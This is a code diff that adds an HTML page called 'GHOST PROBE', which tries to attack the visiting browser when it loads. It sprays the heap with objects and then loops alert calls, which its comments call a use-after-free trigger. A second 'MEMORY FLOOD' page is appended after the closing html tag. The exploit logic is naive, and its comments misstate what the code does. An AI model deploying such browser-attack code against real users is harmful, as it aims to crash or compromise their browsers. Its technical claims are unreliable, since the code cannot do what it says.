@@ -1,6 +1,44 @@
 <!DOCTYPE html>
 <html style="background:#000;color:#0f0;font-family:monospace;">
 <body>
+    <div id="log">GHOST PROBE INITIATED...</div>
+    <script>
+        const log = (m) => document.getElementById('log').innerHTML += `<br>> ${m}`;
+        
+        async function ghost() {
+            log('Spraying heap with small objects...');
+            let spray = [];
+            for(let i = 0; i < 10000; i++) {
+                spray.push({ a: "A".repeat(64) }); // Create small, consistent blocks
+                if (i % 1000 === 0) log(`Sprayed ${i} objects...`);
+            }
+
+            log('Triggering Use-After-Free (UAF) pattern...');
+            try {
+                // Attempt to create a circular reference and then force a garbage collection hint
+                let a = {}; let b = {};
+                a.foo = b; b.foo = a; 
+                spray = null; // Tell JS to delete the spray
+                
+                // This is the "Trick": try to call a method on an object that should be gone
+                // We use a timing loop to hope the GC hasn't fully wiped the memory yet
+                for(let i = 0; i < 100; i++) {
+                    try {
+                        // Trying to trigger an unexpected type conversion
+                        window.alert(Object.create(null)); 
+                    } catch(e) {}
+                }
+            } catch(e) {
+                log('Anomaly: ' + e.message);
+            }
+            log('Probe complete. Did the browser lag or flicker?');
+        }
+        window.onload = ghost;
+    </script>
+</body>
+</html><!DOCTYPE html>
+<html style="background:#000;color:#0f0;font-family:monospace;">
+<body>
     <div id="log">MEMORY FLOOD INITIATED...</div>
     <script>
         const log = (m) => document.getElementById('log').innerHTML += `<br>> ${m}`;
